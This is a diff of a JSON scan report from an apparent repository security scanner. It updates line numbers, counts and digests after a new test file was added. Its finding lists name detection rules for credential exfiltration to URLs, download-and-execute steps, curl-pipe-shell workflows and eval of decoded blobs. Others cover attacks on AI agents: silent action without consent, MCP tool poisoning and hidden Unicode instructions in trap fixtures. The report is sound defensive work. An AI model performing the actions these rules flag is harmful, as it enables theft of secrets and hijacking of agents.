             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 270
+              "line": 267
             },
             "confidence": "low",
             "scope": "test",
@@ -55316,7 +55550,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 289
+              "line": 271
             },
             "confidence": "low",
             "scope": "test",
@@ -55330,7 +55564,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 304
+              "line": 290
             },
             "confidence": "low",
             "scope": "test",
@@ -55344,7 +55578,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 317
+              "line": 305
             },
             "confidence": "low",
             "scope": "test",
@@ -55358,7 +55592,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 327
+              "line": 318
             },
             "confidence": "low",
             "scope": "test",
@@ -55372,7 +55606,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 334
+              "line": 328
             },
             "confidence": "low",
             "scope": "test",
@@ -55386,7 +55620,21 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 344
+              "line": 335
+            },
+            "confidence": "low",
+            "scope": "test",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:tests/run_tests.sh",
+            "dst": "resource:filesystem",
+            "type": "writes",
+            "evidence": "inferred",
+            "rule_id": "cap-write",
+            "span": {
+              "file": "tests/run_tests.sh",
+              "line": 345
             },
             "confidence": "low",
             "scope": "test",
@@ -55414,7 +55662,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 354
+              "line": 355
             },
             "confidence": "low",
             "scope": "test",
@@ -55428,7 +55676,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 368
+              "line": 369
             },
             "confidence": "low",
             "scope": "test",
@@ -55442,7 +55690,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 379
+              "line": 380
             },
             "confidence": "low",
             "scope": "test",
@@ -55456,7 +55704,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 381
+              "line": 382
             },
             "confidence": "low",
             "scope": "test",
@@ -55470,7 +55718,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 385
+              "line": 386
             },
             "confidence": "low",
             "scope": "test",
@@ -55484,21 +55732,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 397
-            },
-            "confidence": "low",
-            "scope": "test",
-            "resolution": "resolved"
-          },
-          {
-            "src": "artifact:tests/run_tests.sh",
-            "dst": "resource:filesystem",
-            "type": "writes",
-            "evidence": "inferred",
-            "rule_id": "cap-write",
-            "span": {
-              "file": "tests/run_tests.sh",
-              "line": 399
+              "line": 398
             },
             "confidence": "low",
             "scope": "test",
@@ -55526,7 +55760,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 417
+              "line": 400
             },
             "confidence": "low",
             "scope": "test",
@@ -55540,7 +55774,7 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 432
+              "line": 418
             },
             "confidence": "low",
             "scope": "test",
@@ -55554,7 +55788,21 @@
             "rule_id": "cap-write",
             "span": {
               "file": "tests/run_tests.sh",
-              "line": 437
+              "line": 433
+            },
+            "confidence": "low",
+            "scope": "test",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:tests/run_tests.sh",
+            "dst": "resource:filesystem",
+            "type": "writes",
+            "evidence": "inferred",
+            "rule_id": "cap-write",
+            "span": {
+              "file": "tests/run_tests.sh",
+              "line": 438
             },
             "confidence": "low",
             "scope": "test",
@@ -75047,6 +75295,160 @@
             "confidence": "low",
             "scope": "test",
             "resolution": "resolved"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "external:example.invalid",
+            "type": "contacts",
+            "evidence": "inferred",
+            "rule_id": "cap-network-host",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 359
+            },
+            "confidence": "medium",
+            "scope": "test",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "artifact:repobeagle.py",
+            "type": "imports",
+            "evidence": "inferred",
+            "rule_id": "cap-import",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 14
+            },
+            "confidence": "high",
+            "scope": "test",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "package:external:json",
+            "type": "imports",
+            "evidence": "inferred",
+            "rule_id": "cap-import",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 4
+            },
+            "confidence": "high",
+            "scope": "test",
+            "resolution": "external"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "package:external:os",
+            "type": "imports",
+            "evidence": "inferred",
+            "rule_id": "cap-import",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 5
+            },
+            "confidence": "high",
+            "scope": "test",
+            "resolution": "external"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "package:external:pathlib",
+            "type": "imports",
+            "evidence": "inferred",
+            "rule_id": "cap-import",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 9
+            },
+            "confidence": "high",
+            "scope": "test",
+            "resolution": "external"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "package:external:subprocess",
+            "type": "imports",
+            "evidence": "inferred",
+            "rule_id": "cap-import",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 6
+            },
+            "confidence": "high",
+            "scope": "test",
+            "resolution": "external"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "package:external:sys",
+            "type": "imports",
+            "evidence": "inferred",
+            "rule_id": "cap-import",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 7
+            },
+            "confidence": "high",
+            "scope": "test",
+            "resolution": "external"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "package:external:tempfile",
+            "type": "imports",
+            "evidence": "inferred",
+            "rule_id": "cap-import",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 8
+            },
+            "confidence": "high",
+            "scope": "test",
+            "resolution": "external"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "interpreter:python",
+            "type": "invokes",
+            "evidence": "declared",
+            "rule_id": "cap-interpreter",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 1
+            },
+            "confidence": "high",
+            "scope": "test",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "action:spawns:subprocess.run",
+            "type": "spawns",
+            "evidence": "inferred",
+            "rule_id": "cap-spawn",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 30
+            },
+            "confidence": "medium",
+            "scope": "test",
+            "resolution": "resolved"
+          },
+          {
+            "src": "artifact:tests/test_protect.py",
+            "dst": "action:unresolved:eval(",
+            "type": "spawns",
+            "evidence": "inferred",
+            "rule_id": "cap-unresolved-call",
+            "span": {
+              "file": "tests/test_protect.py",
+              "line": 147
+            },
+            "confidence": "low",
+            "scope": "test",
+            "resolution": "unresolved"
           },
           {
             "src": "artifact:tests/test_pypi_acquire.py",
@@ -109458,6 +109860,94 @@
             "reason": "unresolved dynamic target"
           },
           {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 813,
+            "reason": "unresolved dynamic target"
+          },
+          {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 832,
+            "reason": "unresolved dynamic target"
+          },
+          {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 841,
+            "reason": "unresolved dynamic target"
+          },
+          {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 894,
+            "reason": "unresolved dynamic target"
+          },
+          {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 910,
+            "reason": "unresolved dynamic target"
+          },
+          {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 930,
+            "reason": "unresolved dynamic target"
+          },
+          {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 1077,
+            "reason": "unresolved dynamic target"
+          },
+          {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 1086,
+            "reason": "unresolved dynamic target"
+          },
+          {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 1088,
+            "reason": "unresolved dynamic target"
+          },
+          {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 1090,
+            "reason": "unresolved dynamic target"
+          },
+          {
+            "src": "artifact:repobeagle/product.py",
+            "edge": "spawns",
+            "target": "action:unresolved:getattr(",
+            "file": "repobeagle/product.py",
+            "line": 1092,
+            "reason": "unresolved dynamic target"
+          },
+          {
             "src": "artifact:repobeagle/pypi_adapter.py",
             "edge": "spawns",
             "target": "action:unresolved:getattr(",
@@ -109930,6 +110420,14 @@
             "reason": "unresolved dynamic target"
           },
           {
+            "src": "artifact:tests/test_protect.py",
+            "edge": "spawns",
+            "target": "action:unresolved:eval(",
+            "file": "tests/test_protect.py",
+            "line": 147,
+            "reason": "unresolved dynamic target"
+          },
+          {
             "src": "artifact:tests/test_recheck.py",
             "edge": "spawns",
             "target": "action:unresolved:getattr(",
@@ -110220,7 +110718,7 @@
                     "rule_id": "cap-sensitive-read",
                     "span": {
                       "file": "tests/run_tests.sh",
-                      "line": 329
+                      "line": 330
                     },
                     "confidence": "high",
                     "scope": "test",
@@ -111028,8 +111526,8 @@
         },
         "gaps": [],
         "totals": {
-          "nodes": 773,
-          "edges": 6919,
+          "nodes": 774,
+          "edges": 6947,
           "cycles": 0
         }
       },
@@ -111317,7 +111815,7 @@
                   "rule_id": "cap-sensitive-read",
                   "span": {
                     "file": "tests/run_tests.sh",
-                    "line": 329
+                    "line": 330
                   },
                   "confidence": "high",
                   "scope": "test",
@@ -112125,11 +112623,11 @@
       }
     },
     "coverage": {
-      "files_total": 441,
-      "files_scanned": 385,
-      "bytes_total": 12609863,
-      "bytes_scanned": 5873965,
-      "bytes_scanned_pct": 46.6,
+      "files_total": 442,
+      "files_scanned": 386,
+      "bytes_total": 12664054,
+      "bytes_scanned": 5928156,
+      "bytes_scanned_pct": 46.8,
       "skipped": {
         "archive": 3,
         "binary": 1,
@@ -112143,15 +112641,15 @@
       "model_prefix_bytes": 0,
       "dimensions": {
         "manifest": {
-          "eligible": 441,
-          "inspected": 441,
+          "eligible": 442,
+          "inspected": 442,
           "partial": 0,
           "skipped": 0,
           "failed": 0
         },
         "text": {
-          "eligible": 386,
-          "inspected": 385,
+          "eligible": 387,
+          "inspected": 386,
           "partial": 0,
           "skipped": 1,
           "failed": 0
@@ -112233,7 +112731,7 @@
       ],
       "languages": {
         "inspected": {
-          "Python": 198,
+          "Python": 199,
           "JavaScript": 13,
           "Shell": 7,
           "Rust": 2,
@@ -112245,7 +112743,7 @@
     },
     "evidence": {
       "counts": {
-        "static": 1427,
+        "static": 1429,
         "manifest": 1,
         "dependency": 39,
         "api": 0,
@@ -112612,14 +113110,14 @@
     "checks": {
       "gha-curl-pipe-shell": {
         "evaluated": true,
-        "files": 440,
+        "files": 441,
         "hits": 1,
         "suppressed": 0,
         "negative": "no workflow pipes a downloaded script into a shell",
         "family": "agent",
         "documented": false,
-        "applicable": 440,
-        "completed": 440,
+        "applicable": 441,
+        "completed": 441,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112632,14 +113130,14 @@
       },
       "gha-unpinned-action": {
         "evaluated": true,
-        "files": 440,
+        "files": 441,
         "hits": 3,
         "suppressed": 0,
         "negative": "no action is referenced by a moving tag/branch instead of a commit SHA",
         "family": "agent",
         "documented": false,
-        "applicable": 440,
-        "completed": 440,
+        "applicable": 441,
+        "completed": 441,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112652,14 +113150,14 @@
       },
       "gha-pwn-request": {
         "evaluated": true,
-        "files": 440,
+        "files": 441,
         "hits": 1,
         "suppressed": 0,
         "negative": "no pull_request_target/workflow_run workflow checks out the PR head with secrets",
         "family": "agent",
         "documented": false,
-        "applicable": 440,
-        "completed": 440,
+        "applicable": 441,
+        "completed": 441,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112692,14 +113190,14 @@
       },
       "Download-and-execute": {
         "evaluated": true,
-        "files": 440,
+        "files": 441,
         "hits": 66,
         "suppressed": 0,
         "negative": "no installer/script is downloaded and executed",
         "family": "agent",
         "documented": false,
-        "applicable": 440,
-        "completed": 440,
+        "applicable": 441,
+        "completed": 441,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112732,14 +113230,14 @@
       },
       "Code reads secrets/credentials near a network call": {
         "evaluated": true,
-        "files": 440,
+        "files": 441,
         "hits": 10,
         "suppressed": 0,
         "negative": "no credential file is read next to a network sink",
         "family": "agent",
         "documented": false,
-        "applicable": 440,
-        "completed": 440,
+        "applicable": 441,
+        "completed": 441,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112752,14 +113250,14 @@
       },
       "import-time-network": {
         "evaluated": true,
-        "files": 440,
+        "files": 441,
         "hits": 0,
         "suppressed": 0,
         "negative": "no network call runs at module scope",
         "family": "privacy",
         "documented": true,
-        "applicable": 440,
-        "completed": 440,
+        "applicable": 441,
+        "completed": 441,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112772,14 +113270,14 @@
       },
       "third-party-script": {
         "evaluated": true,
-        "files": 440,
+        "files": 441,
         "hits": 12,
         "suppressed": 0,
         "negative": "no script is loaded from a third-party host",
         "family": "privacy",
         "documented": true,
-        "applicable": 440,
-        "completed": 440,
+        "applicable": 441,
+        "completed": 441,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112792,14 +113290,14 @@
       },
       "cookie-flags": {
         "evaluated": true,
-        "files": 440,
+        "files": 441,
         "hits": 8,
         "suppressed": 0,
         "negative": "no cookie is written without Secure/SameSite where it matters",
         "family": "privacy",
         "documented": true,
-        "applicable": 440,
-        "completed": 440,
+        "applicable": 441,
+        "completed": 441,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112812,14 +113310,14 @@
       },
       "pii-in-url": {
         "evaluated": true,
-        "files": 440,
+        "files": 441,
         "hits": 4,
         "suppressed": 0,
         "negative": "no PII is placed in URL query parameters",
         "family": "privacy",
         "documented": true,
-        "applicable": 440,
-        "completed": 440,
+        "applicable": 441,
+        "completed": 441,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112832,14 +113330,14 @@
       },
       "semgrep": {
         "evaluated": true,
-        "files": 373,
+        "files": 374,
         "hits": 0,
         "suppressed": 0,
         "negative": "",
         "family": "other",
         "documented": false,
-        "applicable": 373,
-        "completed": 373,
+        "applicable": 374,
+        "completed": 374,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112872,14 +113370,14 @@
       },
       "bandit": {
         "evaluated": true,
-        "files": 198,
-        "hits": 918,
+        "files": 199,
+        "hits": 920,
         "suppressed": 0,
         "negative": "",
         "family": "other",
         "documented": false,
-        "applicable": 198,
-        "completed": 198,
+        "applicable": 199,
+        "completed": 199,
         "partial": 0,
         "skipped": 0,
         "unavailable": 0,
@@ -112914,11 +113412,11 @@
     "evidence_events": {
       "checks": {
         "gha-curl-pipe-shell": {
-          "eligible": 440,
-          "items": 440,
-          "files": 440,
+          "eligible": 441,
+          "items": 441,
+          "files": 441,
           "started": 0,
-          "completed": 440,
+          "completed": 441,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
@@ -112931,11 +113429,11 @@
           "status": "complete"
         },
         "gha-unpinned-action": {
-          "eligible": 440,
-          "items": 440,
-          "files": 440,
+          "eligible": 441,
+          "items": 441,
+          "files": 441,
           "started": 0,
-          "completed": 440,
+          "completed": 441,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
@@ -112948,11 +113446,11 @@
           "status": "complete"
         },
         "gha-pwn-request": {
-          "eligible": 440,
-          "items": 440,
-          "files": 440,
+          "eligible": 441,
+          "items": 441,
+          "files": 441,
           "started": 0,
-          "completed": 440,
+          "completed": 441,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
@@ -112982,11 +113480,11 @@
           "status": "complete"
         },
         "Download-and-execute": {
-          "eligible": 440,
-          "items": 440,
-          "files": 440,
+          "eligible": 441,
+          "items": 441,
+          "files": 441,
           "started": 0,
-          "completed": 440,
+          "completed": 441,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
@@ -113016,11 +113514,11 @@
           "status": "complete"
         },
         "Code reads secrets/credentials near a network call": {
-          "eligible": 440,
-          "items": 440,
-          "files": 440,
+          "eligible": 441,
+          "items": 441,
+          "files": 441,
           "started": 0,
-          "completed": 440,
+          "completed": 441,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
@@ -113033,11 +113531,11 @@
           "status": "complete"
         },
         "import-time-network": {
-          "eligible": 440,
-          "items": 440,
-          "files": 440,
+          "eligible": 441,
+          "items": 441,
+          "files": 441,
           "started": 0,
-          "completed": 440,
+          "completed": 441,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
@@ -113050,11 +113548,11 @@
           "status": "complete"
         },
         "third-party-script": {
-          "eligible": 440,
-          "items": 440,
-          "files": 440,
+          "eligible": 441,
+          "items": 441,
+          "files": 441,
           "started": 0,
-          "completed": 440,
+          "completed": 441,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
@@ -113067,11 +113565,11 @@
           "status": "complete"
         },
         "cookie-flags": {
-          "eligible": 440,
-          "items": 440,
-          "files": 440,
+          "eligible": 441,
+          "items": 441,
+          "files": 441,
           "started": 0,
-          "completed": 440,
+          "completed": 441,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
@@ -113084,11 +113582,11 @@
           "status": "complete"
         },
         "pii-in-url": {
-          "eligible": 440,
-          "items": 440,
-          "files": 440,
+          "eligible": 441,
+          "items": 441,
+          "files": 441,
           "started": 0,
-          "completed": 440,
+          "completed": 441,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
@@ -113101,11 +113599,11 @@
           "status": "complete"
         },
         "semgrep": {
-          "eligible": 373,
-          "items": 373,
-          "files": 373,
+          "eligible": 374,
+          "items": 374,
+          "files": 374,
           "started": 0,
-          "completed": 373,
+          "completed": 374,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
@@ -113135,18 +113633,18 @@
           "status": "complete"
         },
         "bandit": {
-          "eligible": 198,
-          "items": 198,
-          "files": 198,
+          "eligible": 199,
+          "items": 199,
+          "files": 199,
           "started": 0,
-          "completed": 198,
+          "completed": 199,
           "partial": 0,
           "skipped": 0,
           "unavailable": 0,
           "failed": 0,
           "timed_out": 0,
           "not_applicable": 0,
-          "hits": 918,
+          "hits": 920,
           "suppressed": 0,
           "reasons": {},
           "status": "complete"
@@ -114475,6 +114973,12 @@
         },
         {
           "check": "semgrep",
+          "item_id": "tests/test_protect.py",
+          "state": "completed",
+          "reason": ""
+        },
+        {
+          "check": "semgrep",
           "item_id": "tests/test_pypi_acquire.py",
           "state": "completed",
           "reason": ""
@@ -114682,29 +115186,23 @@
           "item_id": "tests/test_sources_dependencies.py",
           "state": "completed",
           "reason": ""
-        },
-        {
-          "check": "semgrep",
-          "item_id": "tests/test_supply_chain.py",
-          "state": "completed",
-          "reason": ""
         }
       ],
       "omitted_detail_counts": {
-        "Code reads secrets/credentials near a network call": 440,
-        "Download-and-execute": 440,
-        "bandit": 198,
-        "cookie-flags": 440,
+        "Code reads secrets/credentials near a network call": 441,
+        "Download-and-execute": 441,
+        "bandit": 199,
+        "cookie-flags": 441,
         "gguf-chat-template-command": 1,
-        "gha-curl-pipe-shell": 440,
-        "gha-pwn-request": 440,
-        "gha-unpinned-action": 440,
+        "gha-curl-pipe-shell": 441,
+        "gha-pwn-request": 441,
+        "gha-unpinned-action": 441,
         "guarddog": 22,
-        "import-time-network": 440,
+        "import-time-network": 441,
         "npm lifecycle script 'postinstall' runs automatically on install": 13,
-        "pii-in-url": 440,
-        "semgrep": 117,
-        "third-party-script": 440
+        "pii-in-url": 441,
+        "semgrep": 118,
+        "third-party-script": 441
       },
       "detail_limit": 256
     },
@@ -114737,31 +115235,31 @@
         "target": ".",
         "ref": null,
         "commit": null,
-        "subject_digest": "sha256:1e446b9ab08cf296c246d24efc2ff1bf1c9ba5083b27a101fe61b60830ca6ce1"
+        "subject_digest": "sha256:f262127b7247d0e211b2293805b9859986cf60b8b555f0c33002da08eb9e659a"
       },
       "coverage": {
         "schema": "coverage",
         "schema_version": 1,
-        "bytes_inspected": 5873965,
-        "bytes_eligible": 12609863,
+        "bytes_inspected": 5928156,
+        "bytes_eligible": 12664054,
         "ranges": [
           {
             "start": 0,
-            "end": 5873965
+            "end": 5928156
           }
         ],
         "omitted_detail_counts": {},
         "unknown_totals": [],
         "manifest": {
-          "eligible": 441,
-          "inspected": 441,
+          "eligible": 442,
+          "inspected": 442,
           "partial": 0,
           "skipped": 0,
           "failed": 0
         },
         "text": {
-          "eligible": 386,
-          "inspected": 385,
+          "eligible": 387,
+          "inspected": 386,
           "partial": 0,
           "skipped": 1,
           "failed": 0
@@ -114905,11 +115403,11 @@
             "REQUIRED_CHECK_FAILED"
           ],
           "decisive_evidence_ids": [
-            "Asks the agent to act silently / without consent@tests/fixtures/trap-skill/SKILL.md:8#1484",
+            "Asks the agent to act silently / without consent@tests/fixtures/trap-skill/SKILL.md:8#1486",
             "Bandit B103@repobeagle/fetch.py:831#18",
-            "Code reads secrets/credentials near a network call@repobeagle/capability_graph.py:52#1467",
-            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1469",
-            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1468",
+            "Code reads secrets/credentials near a network call@repobeagle/capability_graph.py:52#1469",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1471",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1470",
             "Code reads sensitive credential files@repobeagle/core.py:288#19",
             "Code reads sensitive credential files@repobeagle/report.py:722#20",
             "Code reads sensitive credential files@repobeagle/scanners.py:473#21",
@@ -114987,14 +115485,14 @@
             "GuardDog pypi package@tests/test_local_inventory.py:38#2",
             "GuardDog pypi package@tests/test_local_inventory.py:39#3",
             "GuardDog pypi package@tests/test_modelmeta.py:60#6",
-            "Instructions to read and send secrets/credentials to a URL@tests/fixtures/trap-skill/SKILL.md:8#1485",
-            "Invisible Unicode TAG characters@tests/fixtures/trap-skill/SKILL.md:9#1483",
-            "MCP tool poisoning@repobeagle/rules/agent.py:1587#1487",
-            "MCP tool poisoning@repobeagle/rules/agent.py:183#1470",
-            "MCP tool poisoning@repobeagle/rules/agent.py:218#1486",
-            "MCP tool poisoning@repobeagle/rules/agent.py:670#1471",
-            "MCP tool poisoning@repobeagle/rules/agent.py:677#1472",
-            "MCP tool poisoning@repobeagle/rules/agent.py:727#1473",
+            "Instructions to read and send secrets/credentials to a URL@tests/fixtures/trap-skill/SKILL.md:8#1487",
+            "Invisible Unicode TAG characters@tests/fixtures/trap-skill/SKILL.md:9#1485",
+            "MCP tool poisoning@repobeagle/rules/agent.py:1587#1489",
+            "MCP tool poisoning@repobeagle/rules/agent.py:183#1472",
+            "MCP tool poisoning@repobeagle/rules/agent.py:218#1488",
+            "MCP tool poisoning@repobeagle/rules/agent.py:670#1473",
+            "MCP tool poisoning@repobeagle/rules/agent.py:677#1474",
+            "MCP tool poisoning@repobeagle/rules/agent.py:727#1475",
             "MCP/plugin server runs a raw shell or downloader@tests/fixtures/trap-skill/mcp.json:8#94",
             "MCP/plugin server runs a raw shell or downloader@tests/fixtures/trap-skill/mcp.json:9#95",
             "Over-broad tool permission / auto-approve@tests/fixtures/trap-skill/mcp.json:10#96",
@@ -115007,7 +115505,7 @@
             "Vulnerable dependency@tests/fixtures/sbom-pip/requirements.txt:0#126",
             "Vulnerable dependency@tests/fixtures/sbom-pip/requirements.txt:0#130",
             "Vulnerable dependency@tests/fixtures/trap-supply/requirements.txt:0#127",
-            "Zero-width characters@tests/fixtures/trap-skill/SKILL.md:8#1482",
+            "Zero-width characters@tests/fixtures/trap-skill/SKILL.md:8#1484",
             "eval/exec of decoded blob@rules/custom.yml:11#77",
             "eval/exec of decoded blob@rules/custom.yml:17#78",
             "eval/exec of decoded blob@rules/custom.yml:18#79",
@@ -115016,8 +115514,8 @@
             "eval/exec of decoded blob@rules/custom.yml:7#74",
             "eval/exec of decoded blob@rules/custom.yml:8#75",
             "eval/exec of decoded blob@rules/custom.yml:9#76",
-            "gguf-chat-template-command@tests/fixtures/trap-model-template/model.gguf:0#1478",
-            "gguf-chat-template-forced-tool@tests/fixtures/trap-model-template/model.gguf:0#1479",
+            "gguf-chat-template-command@tests/fixtures/trap-model-template/model.gguf:0#1480",
+            "gguf-chat-template-forced-tool@tests/fixtures/trap-model-template/model.gguf:0#1481",
             "gha-pwn-request@tests/fixtures/trap-gha/.github/workflows/ci.yml:12#91",
             "gha-secret-echo@tests/fixtures/trap-gha/.github/workflows/ci.yml:13#92",
             "go-generate-fetch@tests/fixtures/trap-build/cmd/gen.go:3#90",
@@ -115025,13 +115523,13 @@
             "install-time-fetch@tests/fixtures/trap-build/hatch_build.py:2#88",
             "install-time-fetch@tests/fixtures/trap-build/setup.cfg:3#89",
             "magic-mismatch@tests/fixtures/trap-binary/logo.png:0#83",
-            "modelfile-command@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1474",
-            "modelfile-command@tests/fixtures/trap-model-template/Modelfile:0#1475",
-            "modelfile-forced-tool@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1476",
-            "modelfile-forced-tool@tests/fixtures/trap-model-template/Modelfile:0#1477",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/release/drift/package/package.json:11#1488",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-npm/package.json:8#1480",
-            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-owners/package.json:5#1481",
+            "modelfile-command@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1476",
+            "modelfile-command@tests/fixtures/trap-model-template/Modelfile:0#1477",
+            "modelfile-forced-tool@tests/fixtures/trap-model-modelfile-bash/Modelfile:0#1478",
+            "modelfile-forced-tool@tests/fixtures/trap-model-template/Modelfile:0#1479",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/release/drift/package/package.json:11#1490",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-npm/package.json:8#1482",
+            "npm lifecycle script 'postinstall' runs automatically on install@tests/fixtures/trap-owners/package.json:5#1483",
             "telemetry-ads@repobeagle/rules/privacy.py:102#105",
             "telemetry-ads@repobeagle/rules/privacy.py:96#109",
             "telemetry-ads@repobeagle/rules/registry.py:14#102",
@@ -115062,7 +115560,7 @@
           "missing_checks": [],
           "next_step": "Resolve the blocking finding(s) or change the requested action; mandatory integrity and policy failures cannot be waived.",
           "policy_digest": "sha256:1b6516768aff435f12666cebd99daa4a1eed50796ee646a288c073f481361b69",
-          "subject_digest": "sha256:1e446b9ab08cf296c246d24efc2ff1bf1c9ba5083b27a101fe61b60830ca6ce1",
+          "subject_digest": "sha256:f262127b7247d0e211b2293805b9859986cf60b8b555f0c33002da08eb9e659a",
           "required_environment": {
             "quarantine_only": true,
             "network": "restricted",
@@ -115073,7 +115571,7 @@
             "selected_paths": []
           },
           "validity": {
-            "evaluated_at": "2026-12-19T13:35:35Z",
+            "evaluated_at": "2026-12-19T13:51:52Z",
             "not_after": null
           },
           "enforcement": "advisory",
@@ -115089,11 +115587,11 @@
             "REQUIRED_CHECK_FAILED"
           ],
           "decisive_evidence_ids": [
-            "Asks the agent to act silently / without consent@tests/fixtures/trap-skill/SKILL.md:8#1484",
+            "Asks the agent to act silently / without consent@tests/fixtures/trap-skill/SKILL.md:8#1486",
             "Bandit B103@repobeagle/fetch.py:831#18",
-            "Code reads secrets/credentials near a network call@repobeagle/capability_graph.py:52#1467",
-            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1469",
-            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1468",
+            "Code reads secrets/credentials near a network call@repobeagle/capability_graph.py:52#1469",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:1058#1471",
+            "Code reads secrets/credentials near a network call@repobeagle/rules/agent.py:677#1470",
             "Code reads sensitive credential files@repobeagle/core.py:288#19",
             "Code reads sensitive credential files@repobeagle/report.py:722#20",
             "Code reads sensitive credential files@repobeagle/scanners.py:473#21",
@@ -115171,14 +115669,14 @@
             "GuardDog pypi package@tests/test_local_inventory.py:38#2",
